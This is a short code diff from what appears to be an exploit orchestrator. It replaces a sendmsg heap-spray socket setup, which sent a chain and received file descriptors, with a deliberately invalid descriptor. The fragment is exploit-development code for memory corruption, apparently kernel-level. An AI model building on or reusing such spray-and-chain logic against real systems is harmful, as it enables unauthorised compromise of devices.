@@ -382,14 +382,10 @@ class RelapseOrchestrator(RelapseStageMixin):
         for i in range(group_count):
             struct.pack_into('<I', group_ids, i * 4, all_ids[i])
 
-        # ── Setup sendmsg spray socket (if needed) ──
+        # ── Setup sendmsg spray (if needed) ──
         if self.tune['spray_mode'] == 'sendmsg':
-            chain = self.stage_setup_spray_socket()
-            self._send_chain(chain)
-            spray_pair = _recv_exact(conn, 8)
-            self.spray_fd = _u32(spray_pair, 0)
-            aio_fds.extend([_u32(spray_pair, 0), _u32(spray_pair, 4)])
-            print(f'  Spray socket: fd={self.spray_fd}')
+            self.spray_fd = 0
+            print(f'  Sendmsg spray: fd={self.spray_fd} (intentional EBADF)')
             _phase('spray_socket')
 
         # ── Arm OID A ──
